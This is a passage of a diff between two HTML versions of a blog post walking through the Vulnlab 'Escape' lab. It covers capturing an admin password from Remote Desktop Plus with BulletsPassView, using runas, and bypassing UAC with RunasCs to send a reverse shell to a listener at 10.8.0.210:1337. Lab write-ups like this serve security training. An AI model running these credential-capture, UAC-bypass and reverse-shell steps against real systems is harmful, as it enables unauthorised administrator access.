Viewer</span><br><span class="line is-out">d-----         12/7/2019   1:54 AM                Windows Portable Devices</span><br><span class="line is-out">d-----         12/7/2019   1:31 AM                WindowsPowerShell</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">PS C:\Program Files (x86)&gt; </span>cd &#x27;.\Remote Desktop Plus\&#x27;</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\Program Files (x86)\Remote Desktop Plus&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\Program Files (x86)\Remote Desktop Plus</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----         3/13/2018  10:47 PM         267264 rdp.exe</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\&gt; </span>cd &#x27;.\Program Files (x86)\&#x27;</span>
+<span class="is-cmd"><span class="m-prompt">PS C:\Program Files (x86)&gt; </span>ls</span>
+
+    Directory: C:\Program Files (x86)
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----         12/7/2019   1:31 AM                Common Files
+d-----          2/3/2024   3:07 AM                Internet Explorer
+d-----          2/3/2024   3:14 AM                Microsoft
+d-----         12/7/2019   1:31 AM                Microsoft.NET
+d-----          2/3/2024   3:03 AM                Remote Desktop Plus
+d-----          2/3/2024   3:07 AM                Windows Defender
+d-----          2/3/2024   3:07 AM                Windows Mail
+d-----          2/3/2024   3:07 AM                Windows Media Player
+d-----         12/7/2019   1:54 AM                Windows Multimedia Platform
+d-----         12/7/2019   1:50 AM                Windows NT
+d-----          2/3/2024   3:07 AM                Windows Photo Viewer
+d-----         12/7/2019   1:54 AM                Windows Portable Devices
+d-----         12/7/2019   1:31 AM                WindowsPowerShell
+
+<span class="is-cmd"><span class="m-prompt">PS C:\Program Files (x86)&gt; </span>cd &#x27;.\Remote Desktop Plus\&#x27;</span>
+<span class="is-cmd"><span class="m-prompt">PS C:\Program Files (x86)\Remote Desktop Plus&gt; </span>ls</span>
+
+    Directory: C:\Program Files (x86)\Remote Desktop Plus
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         3/13/2018  10:47 PM         267264 rdp.exe</pre></div></figure>
 <p>Let’s start Remote Desktop Plus and load the profile.xml file inside it by going to <code class="nb">Manage profiles</code> -&gt; <code class="nb">Import and export</code> -&gt; <code class="nb">Import profiles</code>. You’ll need to place the profile.xml file in the Downloads folder since that’s the only location from which we can load files. Now, we can capture the password from memory using  a tool called <a target="_blank" rel="noopener" href="https://www.nirsoft.net/utils/bullets_password_view.html">BulletsPassView</a>. We just need to start the tool when the profile gets loaded into the RDP program, and it will immediately find the password, as shown here:<br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2Fbcb959d9-e6ad-43e1-8a12-e670df367942%2FUntitled.png?table=block&id=f0df4d26-6ae2-49a0-b884-e90bebe5b3e3&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=1420&userId=&cache=v2" alt="Untitled"><br>This is the password of the <code class="nb">admin</code> user, who is in the Administrators group.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>net user admin</span><br><span class="line is-out">User name                    admin</span><br><span class="line is-out">Full Name</span><br><span class="line is-out">Comment</span><br><span class="line is-out">User&#x27;s comment</span><br><span class="line is-out">Country/region code          000 (System Default)</span><br><span class="line is-out">Account active               Yes</span><br><span class="line is-out">Account expires              Never</span><br><span class="line is-out"></span><br><span class="line is-out">Password last set            2/3/2024 3:45:01 AM</span><br><span class="line is-out">Password expires             Never</span><br><span class="line is-out">Password changeable          2/3/2024 3:45:01 AM</span><br><span class="line is-out">Password required            No</span><br><span class="line is-out">User may change password     Yes</span><br><span class="line is-out"></span><br><span class="line is-out">Workstations allowed         All</span><br><span class="line is-out">Logon script</span><br><span class="line is-out">User profile</span><br><span class="line is-out">Home directory</span><br><span class="line is-out">Last logon                   2/3/2024 5:30:47 AM</span><br><span class="line is-out"></span><br><span class="line is-out">Logon hours allowed          All</span><br><span class="line is-out"></span><br><span class="line is-out">Local Group Memberships      *Administrators</span><br><span class="line is-out">Global Group memberships     *None</span><br><span class="line is-out">The command completed successfully.</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>net user admin</span>
+User name                    admin
+Full Name
+Comment
+User&#x27;s comment
+Country/region code          000 (System Default)
+Account active               Yes
+Account expires              Never
+
+Password last set            2/3/2024 3:45:01 AM
+Password expires             Never
+Password changeable          2/3/2024 3:45:01 AM
+Password required            No
+User may change password     Yes
+
+Workstations allowed         All
+Logon script
+User profile
+Home directory
+Last logon                   2/3/2024 5:30:47 AM
+
+Logon hours allowed          All
+
+Local Group Memberships      *Administrators
+Global Group memberships     *None
+The command completed successfully.</pre></div></figure>
 <p>Now that we have the password, we can use <code class="nb">runas</code> to spawn a command prompt as the admin user:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>runas /user:admin cmd</span><br><span class="line is-out">Enter the password for admin:</span><br><span class="line is-out">Attempting to start cmd as user &quot;ESCAPE\admin&quot; ...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>runas /user:admin cmd</span>
+Enter the password for admin:
+Attempting to start cmd as user &quot;ESCAPE\admin&quot; ...</pre></div></figure>
 <h2 id="UAC-Bypass"><a href="#UAC-Bypass" class="headerlink" title="UAC Bypass"></a>UAC Bypass</h2><p>Although the use is in the Administrators group, he doesn’t have any privileges and that’s because of UAC</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\Windows\system32&gt;whoami</span><br><span class="line">escape\admin</span><br><span class="line"></span><br><span class="line">C:\Windows\system32&gt;whoami /priv</span><br><span class="line"></span><br><span class="line">PRIVILEGES INFORMATION</span><br><span class="line">----------------------</span><br><span class="line"></span><br><span class="line">Privilege Name                Description                          State</span><br><span class="line">============================= ==================================== ========</span><br><span class="line">SeShutdownPrivilege           Shut down the system                 Disabled</span><br><span class="line">SeChangeNotifyPrivilege       Bypass traverse checking             Enabled</span><br><span class="line">SeUndockPrivilege             Remove computer from docking station Disabled</span><br><span class="line">SeIncreaseWorkingSetPrivilege Increase a process working set       Disabled</span><br><span class="line">SeTimeZonePrivilege           Change the time zone                 Disabled</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\Windows\system32&gt;whoami
+escape\admin
+
+C:\Windows\system32&gt;whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                          State
+============================= ==================================== ========
+SeShutdownPrivilege           Shut down the system                 Disabled
+SeChangeNotifyPrivilege       Bypass traverse checking             Enabled
+SeUndockPrivilege             Remove computer from docking station Disabled
+SeIncreaseWorkingSetPrivilege Increase a process working set       Disabled
+SeTimeZonePrivilege           Change the time zone                 Disabled</pre></div></figure>
 <p>To bypass UAC, we can use <code class="nb">RunasCs.exe</code> with the <code class="nb">--bypass-uac</code> flag:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>.\r.exe admin &lt;REDACTED&gt; -r 10.8.0.210:1337 cmd --bypass-uac</span><br><span class="line is-out"></span><br><span class="line is-out">[+] Running in session 2 with process function CreateProcessWithLogonW()</span><br><span class="line is-out">[+] Using Station\Desktop: WinSta0\Default</span><br><span class="line is-out">[+] Async process &#x27;C:\Windows\system32\cmd.exe&#x27; with pid 1376 created in background.</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Downloads&gt; </span>.\r.exe admin &lt;REDACTED&gt; -r 10.8.0.210:1337 cmd --bypass-uac</span>
+
+[+] Running in session 2 with process function CreateProcessWithLogonW()
+[+] Using Station\Desktop: WinSta0\Default
+[+] Async process &#x27;C:\Windows\system32\cmd.exe&#x27; with pid 1376 created in background.</pre></div></figure>
 <p>As you can see, we got a shell as the admin user with all privileges:</p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nc -nlvp 1337</span><br><span class="line is-out">Listening on 0.0.0.0 1337</span><br><span class="line is-out">Connection received on 10.10.103.87 51648</span><br><span class="line is-out">Microsoft Windows [Version 10.0.19045.3996]</span><br><span class="line is-out">(c) Microsoft Corporation. All rights reserved.</span><br><span class="line is-out"></span><br><span class="line is-out">C:\Windows\system32&gt;whoami /priv</span><br><span class="line is-out"></span><br><span class="line is-out">PRIVILEGES INFORMATION</span><br><span class="line is-out">----------------------</span><br><span class="line is-out"></span><br><span class="line is-out">Privilege Name                            Description                                                        State</span><br><span class="line is-out">========================================= ================================================================== ========</span><br><span class="line is-out">SeIncreaseQuotaPrivilege                  Adjust memory quotas for a process                                 Enabled</span><br><span class="line is-out">SeSecurityPrivilege                       Manage auditing and security log                                   Enabled</span><br><span class="line is-out">SeTakeOwnershipPrivilege                  Take ownership of files or other objects                           Disabled</span><br><span class="line is-out">SeLoadDriverPrivilege                     Load and unload device drivers                                     Disabled</span><br><span class="line is-out">SeSystemProfilePrivilege                  Profile system performance                                         Enabled</span><br><span class="line is-out">SeSystemtimePrivilege                     Change the system time                                             Enabled</span><br><span class="line is-out">SeProfileSingleProcessPrivilege           Profile single process                                             Enabled</span><br><span class="line is-out">SeIncreaseBasePriorityPrivilege           Increase scheduling priority                                       Enabled</span><br><span class="line is-out">SeCreatePagefilePrivilege                 Create a pagefile                                                  Enabled</span><br><span class="line is-out">SeBackupPrivilege                         Back up files and directories                                      Disabled</span><br><span class="line is-out">SeRestorePrivilege                        Restore files and directories                                      Disabled</span><br><span class="line is-out">SeShutdownPrivilege                       Shut down the system                                               Enabled</span><br><span class="line is-out">SeDebugPrivilege                          Debug programs                                                     Disabled</span><br><span class="line is-out">SeSystemEnvironmentPrivilege              Modify firmware environment values                                 Enabled</span><br><span class="line is-out">SeChangeNotifyPrivilege                   Bypass traverse checking                                           Enabled</span><br><span class="line is-out">SeRemoteShutdownPrivilege                 Force shutdown from a remote system                                Enabled</span><br><span class="line is-out">SeUndockPrivilege                         Remove computer from docking station                               Enabled</span><br><span class="line is-out">SeManageVolumePrivilege                   Perform volume maintenance tasks                                   Enabled</span><br><span class="line is-out">SeImpersonatePrivilege                    Impersonate a client after authentication                          Disabled</span><br><span class="line is-out">SeCreateGlobalPrivilege                   Create global objects                                              Enabled</span><br><span class="line is-out">SeIncreaseWorkingSetPrivilege             Increase a process working set                                     Enabled</span><br><span class="line is-out">SeTimeZonePrivilege                       Change the time zone                                               Enabled</span><br><span class="line is-out">SeCreateSymbolicLinkPrivilege             Create symbolic links                                              Enabled</span><br><span class="line is-out">SeDelegateSessionUserImpersonatePrivilege Obtain an impersonation token for another user in the same session Disabled</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 37 lines">Show all 37 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nc -nlvp 1337</span>
+Listening on 0.0.0.0 1337
+Connection received on 10.10.103.87 51648
+Microsoft Windows [Version 10.0.19045.3996]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32&gt;whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                            Description                                                        State
+========================================= ================================================================== ========
+SeIncreaseQuotaPrivilege                  Adjust memory quotas for a process                                 Enabled
+SeSecurityPrivilege                       Manage auditing and security log                                   Enabled
+SeTakeOwnershipPrivilege                  Take ownership of files or other objects                           Disabled
+SeLoadDriverPrivilege                     Load and unload device drivers                                     Disabled
+SeSystemProfilePrivilege                  Profile system performance                                         Enabled
+SeSystemtimePrivilege                     Change the system time                                             Enabled
+SeProfileSingleProcessPrivilege           Profile single process                                             Enabled
+SeIncreaseBasePriorityPrivilege           Increase scheduling priority                                       Enabled
+SeCreatePagefilePrivilege                 Create a pagefile                                                  Enabled
+SeBackupPrivilege                         Back up files and directories                                      Disabled
+SeRestorePrivilege                        Restore files and directories                                      Disabled
+SeShutdownPrivilege                       Shut down the system                                               Enabled
+SeDebugPrivilege                          Debug programs                                                     Disabled
+SeSystemEnvironmentPrivilege              Modify firmware environment values                                 Enabled
+SeChangeNotifyPrivilege                   Bypass traverse checking                                           Enabled
+SeRemoteShutdownPrivilege                 Force shutdown from a remote system                                Enabled
+SeUndockPrivilege                         Remove computer from docking station                               Enabled
+SeManageVolumePrivilege                   Perform volume maintenance tasks                                   Enabled
+SeImpersonatePrivilege                    Impersonate a client after authentication                          Disabled
+SeCreateGlobalPrivilege                   Create global objects                                              Enabled
+SeIncreaseWorkingSetPrivilege             Increase a process working set                                     Enabled
+SeTimeZonePrivilege                       Change the time zone                                               Enabled
+SeCreateSymbolicLinkPrivilege             Create symbolic links                                              Enabled
+SeDelegateSessionUserImpersonatePrivilege Obtain an impersonation token for another user in the same session Disabled</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 37 lines">Show all 37 lines</button></div></figure>
 <p>Now we can grab the root flag:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\Windows\system32&gt;cd C:\users\administrator\desktop</span><br><span class="line"></span><br><span class="line">C:\Users\Administrator\Desktop&gt;type root.txt</span><br><span class="line">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\Windows\system32&gt;cd C:\users\administrator\desktop
+
+C:\Users\Administrator\Desktop&gt;type root.txt
+VL&#123;REDACTED&#125;</pre></div></figure>
 <p>That concludes this box. I hope you learned something new! 🐱</p>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/windows/">#windows</a></li><li><a href="/tags/kiosk-escape/">#kiosk escape</a></li><li><a href="/tags/applocker-bypass/">#applocker bypass</a></li><li><a href="/tags/uac-bypass/">#uac bypass</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Sendai-Vulnlab/" rel="prev" style="--h: 227">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Sendai - Vulnlab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/ADCS-Attacks-with-Certipy/" rel="next" style="--h: 298">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">ADCS Attacks with Certipy</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Lock-Vulnlab/" style="--h: 244">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/lock-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Lock - Vulnlab</span>
-                  <time datetime="2024-01-20T18:44:31.000Z">Jan 20, 2024</time>
-                </a>
-              
-                <a class="related-card" href="/Job-Vulnlab/" style="--h: 298">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/job-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Job - Vulnlab</span>
-                  <time datetime="2023-10-25T12:19:27.000Z">Oct 25, 2023</time>
-                </a>
-              
-                <a class="related-card" href="/Media-Vulnlab/" style="--h: 289">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/media-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Media - Vulnlab</span>
-                  <time datetime="2023-10-19T18:08:57.000Z">Oct 19, 2023</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#RDP"><span class="toc-text">RDP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Kiosk-Escape"><span class="toc-text">Kiosk Escape</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#User"><span class="toc-text">User</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#UAC-Bypass"><span class="toc-text">UAC Bypass</span></a></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/windows/">#windows</a></li><li><a href="/tags/kiosk-escape/">#kiosk escape</a></li><li><a href="/tags/applocker-bypass/">#applocker bypass</a></li><li><a href="/tags/uac-bypass/">#uac bypass</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Sendai-Vulnlab/" rel="prev"><small>Older</small><span>Sendai - Vulnlab</span></a>
+          <a class="is-next" href="/ADCS-Attacks-with-Certipy/" rel="next"><small>Newer</small><span>ADCS Attacks with Certipy</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Lock-Vulnlab/">Lock - Vulnlab</a><time datetime="2024-01-20T18:44:31.000Z">Jan 2024</time></li><li><a href="/Job-Vulnlab/">Job - Vulnlab</a><time datetime="2023-10-25T12:19:27.000Z">Oct 2023</time></li><li><a href="/Media-Vulnlab/">Media - Vulnlab</a><time datetime="2023-10-19T18:08:57.000Z">Oct 2023</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#RDP"><span class="toc-text">RDP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Kiosk-Escape"><span class="toc-text">Kiosk Escape</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#User"><span class="toc-text">User</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#UAC-Bypass"><span class="toc-text">UAC Bypass</span></a></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
